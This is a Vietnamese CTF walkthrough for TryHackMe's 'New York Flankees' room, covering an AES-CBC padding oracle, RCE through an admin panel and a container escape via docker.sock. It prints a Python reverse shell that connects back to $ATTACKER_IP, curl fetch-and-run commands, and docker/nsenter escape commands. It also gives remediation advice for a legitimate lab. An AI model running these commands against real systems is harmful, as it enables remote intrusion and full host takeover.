@@ -1,0 +1,173 @@
+---
+title: 'New York Flankees'
+description: 'Một padding oracle AES-CBC trên endpoint /api/debug giải mã cred admin; admin panel chạy lệnh cho một Python reverse shell vào container Docker, và docker.sock ghi được mount host để lên root.'
+date: 2026-08-04
+platform: tryhackme
+room: 'New York Flankees'
+roomUrl: 'https://tryhackme.com/room/thenewyorkflankees'
+difficulty: medium
+tags:
+  - 'web'
+  - 'crypto'
+  - 'padding-oracle'
+  - 'rce'
+  - 'docker'
+  - 'container-escape'
+  - 'privesc'
+  - 'python'
+vulnClasses:
+  - 'padding oracle attack'
+  - 'exposed debug interface'
+  - 'authenticated remote code execution'
+  - 'privileged container escape'
+translation: done
+draft: false
+---
+
+## **TryHackMe: New York Flankees — Một Padding Oracle, Một RCE Qua Admin Panel, Và Container Escape Qua docker.sock**
+
+_Walkthrough cho phòng độ khó medium "The New York Flankees" trên TryHackMe. Một trang debug lộ ra endpoint_ _`/api/debug/<HEX>`_ _với các chú thích hô to AES, CBC và PKCS — còn nhà tài trợ thì là "Oracle." Đây là một_ **_padding oracle AES-CBC_** _kinh điển: ta giải mã bản mã từ mã nguồn trang để lấy cred admin, đăng nhập, lợi dụng command execution của admin panel để lấy một Python reverse shell, và đáp xuống với quyền root bên trong một container Docker. Một_ _`docker.sock`_ _ghi được cho phép ta mount filesystem của host và_ _`nsenter`_ _vào PID 1 để lấy root trên máy._
+
+> Flag, cred và khoá mã hoá được che. IP máy tấn công hiển thị dưới dạng `$ATTACKER_IP` và octet log mục tiêu là `10.x.x.x`. The New York Flankees là phòng luyện tập hợp pháp trên TryHackMe; mọi thao tác được thực hiện trên mục tiêu được phép đó.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+Cổng 8080 phục vụ một app có trang debug **Stefan Test**. Mã nguồn của nó gọi `GET /api/debug/<HEX_DATA>`, chú thích nêu **AES / CBC / PKCS**, và nhà tài trợ đúng nghĩa là **Oracle** — một **padding oracle**. Endpoint lộ tính hợp lệ của padding (padding hợp lệ vs `Decryption error`), nên **padre** (hoặc padbuster) chạy một **padding oracle attack AES-CBC** để giải mã bản mã → cred admin **`stefan1197:<redacted>`** (flag đầu tiên). Đăng nhập, **admin panel thực thi lệnh** (chỉ trả OK). `nc` bị chặn nhưng **python3** chạy được, nên ta `curl` một Python reverse shell về `/tmp` và chạy nó → **root bên trong một container Docker**. `env` đổ ra flag của admin panel và docker cùng `CTF_ENCRYPTION_KEY`/`IV`. **deepce** xác nhận **`/run/docker.sock`** **ghi được**; ta `docker run` một image có sẵn với `-v /:/host` / `--privileged --pid=host` và **`nsenter --target 1`** vào các namespace của host → root trên host → **flag.txt**.
+
+</Callout>
+
+### **Mục tiêu**
+
+```text
+export IP=<target-ip>
+export ATTACKER_IP=<your-tun0-ip>
+```
+
+```text
+PORT     STATE SERVICE VERSION
+22/tcp   open  ssh     OpenSSH 8.2p1 Ubuntu
+8080/tcp open  http    (padding-oracle-app) — "Hello world!"
+```
+
+Trang có các liên kết Blog, **Stefan Test**, và **Admin Login**. Admin Login không trả phản hồi (không enum user, không spray). Stefan Test là một trang debug tĩnh — và đó là nơi chuỗi bắt đầu.
+
+### **Bước 1 — Nhận ra padding oracle**
+
+Mã nguồn trang Stefan Test chứa một đoạn JS gọi endpoint debug với một blob hex dài, kèm chú thích AES/CBC/PKCS:
+
+```text
+// Submit the AES/CBC/PKCS payload to get an auth token
+xhr.open("GET", "http://localhost/api/debug/" +
+  "39353661...1F810EF4", true);   // <IV || ciphertext> as hex
+```
+
+Gửi đúng chuỗi hex gốc trả về _"Custom authentication successful"_; lật bất kỳ byte nào trả về lỗi giải mã/padding. Một nhà tài trợ tên "Oracle" cộng AES-CBC cộng một oracle về tính hợp lệ của padding chính là toàn bộ gợi ý.
+
+<Callout type="insight">
+
+AES-CBC với PKCS#7 lộ một bit mỗi request — _padding có hợp lệ không?_ — và thế là đủ. Một chosen-ciphertext attack phục hồi trạng thái trung gian theo từng khối và, XOR với khối ciphertext trước đó, ra plaintext. Không bao giờ cần khoá: chính các thông báo lỗi của server giải mã giúp bạn.
+
+</Callout>
+
+### **Bước 2 — Giải mã bản mã (padre / padbuster)**
+
+`padre` nhanh, xác nhận oracle, block size 16, và giải mã blob ra cred:
+
+```text
+./padre-linux-amd64 -err "Decryption error" -e lhex \
+  -u 'http://$IP:8080/api/debug/$' \
+  '39353661...1F810EF4'
+# [+] padding oracle confirmed   detected block length: 16
+# [1/1] stefan1197:<redacted>
+```
+
+Cùng việc đó với `padbuster` kinh điển (block size 16, encoding lower-hex `-encoding 1`) giải mã khối 1 ra `stefan1197:<redacted>` — cred admin console và câu trả lời cho câu hỏi đầu tiên.
+
+### **Bước 3 — Command execution qua admin panel → Python reverse shell**
+
+Đăng nhập admin panel lộ ra flag admin panel và một ô lệnh chỉ trả _OK_ khi thành công. `nc` và ping thường thất bại — môi trường bị hạn chế (một container) — nhưng **python3** có sẵn. Vì vậy ta phục vụ một Python reverse shell, kéo về bằng `curl`, và chạy:
+
+```text
+# revshell.py
+import os,pty,socket;s=socket.socket();s.connect(("$ATTACKER_IP",4444));[os.dup2(s.fileno(),f)for f in(0,1,2)];pty.spawn("bash")
+```
+
+```text
+# via the admin command box:
+curl http://$ATTACKER_IP/revshell.py -o /tmp/revshell.py
+chmod +x /tmp/revshell.py
+python3 /tmp/revshell.py
+```
+
+```text
+nc -lvnp 4444
+# connect from 10.x.x.x
+root@02e849f307cc:/# id
+# uid=0(root) gid=0(root)
+```
+
+Ta là root — nhưng bên trong một container Docker (có `.dockerenv`). `env` làm lộ mọi thứ, gồm các flag và khoá AES/IV đằng sau cả phòng:
+
+```text
+root@02e849f307cc:/# env
+# CTF_ADMIN_PANEL_FLAG=THM{<redacted>}
+# CTF_DOCKER_FLAG=THM{<redacted>}
+# CTF_USERNAME=stefan1197
+# CTF_PASSWORD=<redacted>
+# CTF_ENCRYPTION_KEY=<redacted>   CTF_ENCRYPTION_IV=<redacted>
+```
+
+### **Bước 4 — Thoát container qua docker.sock ghi được**
+
+**deepce** (và kiểm tra thủ công) cho thấy Docker socket được mount vào container và ghi được:
+
+```text
+find / -type f -name docker.sock 2>/dev/null   # /run/docker.sock
+ls -al /run/docker.sock
+# srw-rw---- 1 root 119 0 ... /run/docker.sock   (writable -> we can talk to the daemon)
+```
+
+Socket ghi được nghĩa là kiểm soát toàn bộ Docker daemon. Ta liệt kê các image đã có trên host rồi khởi động một image mount root của host, sau đó vào các namespace của host bằng `nsenter` trên PID 1:
+
+```text
+docker images   # padding-oracle-app_web, gradle:7-jdk11 (d5954e1d9fa4), openjdk:11 ...
+
+docker run -it -v /:/host d5954e1d9fa4 chroot /host/ bash
+docker run -it --rm --pid=host --privileged d5954e1d9fa4 bash
+nsenter --target 1 --mount --uts --ipc --net --pid -- bash
+# root@ip-10-x-x-x:/#   (host namespace)
+cat /flag.txt
+# THM{<redacted>}
+```
+
+### **Impact**
+
+<Callout type="critical">
+
+**Nghiêm trọng — từ không xác thực lên root của host (CVSS 3.1 \~9.8,** **`AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H`\*\***).** Một endpoint debug biến AES-CBC thành một decryption oracle, trao cred admin mà không cần khoá và không cần brute force. Admin panel sau đó cung cấp thực thi lệnh đã xác thực, mà trong một container có **`docker.sock`\*\* **ghi được** thì tương đương root trên host: bất kỳ ai chạm được daemon đều có thể mount `/` và vào namespace của PID 1. Thay đổi phạm vi (container → host) là toàn diện.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+1. **Loại bỏ padding oracle.** Dùng mã hoá có xác thực (AES-GCM) hoặc encrypt-then-MAC, trả về một lỗi chung duy nhất cho mọi thất bại giải mã, và không bao giờ phơi một endpoint debug giải-mã-rồi-báo-lỗi trong production.
+2. **Không thực thi đầu vào người dùng.** Admin panel không nên chạy lệnh tùy ý; nếu bắt buộc, dùng allow-list chặt và không shell.
+3. **Không bao giờ mount** **`docker.sock`** **vào container** — nó tương đương root của host. Nếu app thực sự cần daemon, dùng một API trung gian ít đặc quyền, và chạy container không đặc quyền với root FS chỉ-đọc.
+4. **Xoay vòng** **`CTF_ENCRYPTION_KEY`\*\***/IV bị lộ và mọi cred\*\*, và giữ bí mật ra khỏi biến môi trường tiến trình nơi bất kỳ RCE nào cũng đọc được.
+
+</Callout>
+
+### **Điểm rút ra**
+
+- **Gợi ý nằm trong mã nguồn — và ở nhà tài trợ.** AES + CBC + PKCS + "Oracle" là một padding oracle; endpoint `/api/debug` rò rỉ chính là oracle.
+- **Padding oracle không cần khoá.** Các phản hồi padding hợp-lệ/không-hợp-lệ của server giải mã giúp bạn — ở đây ra thẳng cred admin.
+- **`whoami`** **ra root vẫn có thể là tù nhân.** Root bên trong một container chỉ mạnh bằng đường thoát của nó; luôn kiểm tra `.dockerenv` và socket được mount.
+- **`docker.sock`** **ghi được là kết thúc cuộc chơi.** Mount host, `chroot`/`nsenter`, xong — container-to-host root trong ba lệnh.
+
+Cảm ơn bạn đã đọc. The New York Flankees nối một lỗi crypto gọn gàng vào một container escape kinh điển — nhắc ta rằng một oracle "debug" và một Docker socket mount cho tiện, mỗi cái đều đủ để mất cả host.
